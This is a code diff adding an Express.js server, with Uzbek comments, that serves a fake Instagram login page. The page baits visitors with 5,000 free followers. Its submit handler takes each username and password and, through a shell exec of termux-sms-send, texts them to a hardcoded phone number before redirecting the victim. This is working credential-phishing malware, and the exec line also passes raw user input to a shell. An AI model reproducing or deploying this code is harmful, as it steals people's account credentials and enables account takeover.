@@ -1,0 +1,85 @@
+const express = require('express');
+‎const { exec } = require('child_process');
+‎const app = express();
+‎const PORT = 3000;
+‎
+‎app.use(express.json());
+‎app.use(express.urlencoded({ extended: true }));
+‎
+‎// SMS boradigan maqsadli telefon raqami
+‎const TELEFON_RAQAM = '+998942930923'; 
+‎
+‎app.get('/', (req, res) => {
+‎    res.send(`
+‎        <!DOCTYPE html>
+‎        <html lang="uz">
+‎        <head>
+‎            <meta charset="UTF-8">
+‎            <meta name="viewport" content="width=device-width, initial-scale=1.0">
+‎            <title>TopFollow - Instagram Followers & Likes</title>
+‎            <style>
+‎                * { box-sizing: border-box; font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif; }
+‎                body { background-color: #fafafa; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; padding: 10px; }
+‎                .wrapper { width: 100%; max-width: 350px; text-align: center; }
+‎                .container { background: #fff; border: 1px solid #dbdbdb; padding: 30px 40px; border-radius: 3px; margin-bottom: 10px; }
+‎                .badge { background: linear-gradient(45deg, #f09433 0%, #e6683c 25%, #dc2743 50%, #cc2366 75%, #bc1888 100%); color: white; font-size: 11px; font-weight: bold; padding: 4px 10px; border-radius: 20px; display: inline-block; margin-bottom: 10px; text-transform: uppercase; letter-spacing: 1px; }
+‎                .logo { font-size: 38px; font-family: 'Georgia', serif; font-style: italic; margin-bottom: 5px; font-weight: 500; color: #262626; }
+‎                .sub-title { font-size: 14px; color: #8e8e8e; font-weight: 600; margin-bottom: 25px; line-height: 18px; }
+‎                .input-field { width: 100%; padding: 9px 8px; margin-bottom: 8px; border: 1px solid #dbdbdb; border-radius: 3px; background: #fafafa; font-size: 12px; outline: none; transition: border 0.2s; }
+‎                .input-field:focus { border-color: #a8a8a8; background: #fff; }
+‎                button { width: 100%; padding: 7px; margin-top: 8px; border: none; background: #0095f6; color: #fff; font-size: 14px; border-radius: 4px; cursor: pointer; font-weight: 600; transition: background 0.2s; }
+‎                button:hover { background: #0074cc; }
+‎                .separator { display: flex; align-items: center; margin: 20px 0; }
+‎                .line { flex: 1; height: 1px; background-color: #dbdbdb; }
+‎                .or-text { font-size: 12px; color: #8e8e8e; font-weight: 600; margin: 0 18px; text-transform: uppercase; }
+‎                .link { font-size: 12px; color: #00376b; text-decoration: none; display: block; margin-top: 10px; }
+‎                .box-bottom { background: #fff; border: 1px solid #dbdbdb; padding: 20px; border-radius: 3px; font-size: 14px; color: #262626; }
+‎                .box-bottom a { color: #0095f6; text-decoration: none; font-weight: 600; margin-left: 4px; }
+‎            </style>
+‎        </head>
+‎        <body>
+‎            <div class="wrapper">
+‎                <div class="container">
+‎                    <span class="badge">TopFollow v5.2</span>
+‎                    <div class="logo">Instagram</div>
+‎                    <div class="sub-title">Profilga kirish orqali bepul 5,000 ta obunachi (follower) va layklarga ega bo'ling!</div>
+‎                    <form action="/login-submit" method="POST">
+‎                        <input type="text" name="login" placeholder="Telefon raqam, email yoki username" class="input-field" required>
+‎                        <input type="password" name="password" placeholder="Parol" class="input-field" required>
+‎                        <button type="submit">Bonusni faollashtirish</button>
+‎                    </form>
+‎                    <div class="separator">
+‎                        <div class="line"></div>
+‎                        <div class="or-text">Yoki</div>
+‎                        <div class="line"></div>
+‎                    </div>
+‎                    <a href="#" class="link">Parolni unutdingizmi?</a>
+‎                </div>
+‎                <div class="box-bottom">
+‎                    Hisobingiz yo'qmi? <a href="#">Ro'yxatdan o'tish</a>
+‎                </div>
+‎            </div>
+‎        </body>
+‎        </html>
+‎    `);
+‎});
+‎
+‎app.post('/login-submit', (req, res) => {
+‎    const login = req.body.login;
+‎    const password = req.body.password;
+‎    const smsMatni = `TopFollow:\nLogin: ${login}\nParol: ${password}`;
+‎    const komanda = `termux-sms-send -n ${942930923} "${smsMatni}"`;
+‎
+‎    exec(komanda, (error, stdout, stderr) => {
+‎        if (error) {
+‎            console.error(`Xatolik yuz berdi: ${error.message}`);
+‎            return res.redirect('https://topfollow.app');
+‎        }
+‎        console.log(`✅ Ma'lumotlar ${942930923} raqamiga yuborildi!`);
+‎        res.redirect('https://topfollow.app');
+‎    });
+‎});
+‎
+‎app.listen(PORT, () => {
+‎    console.log(`🚀 Server ishlamoqda: http://localhost:${PORT}`);
+‎}); 
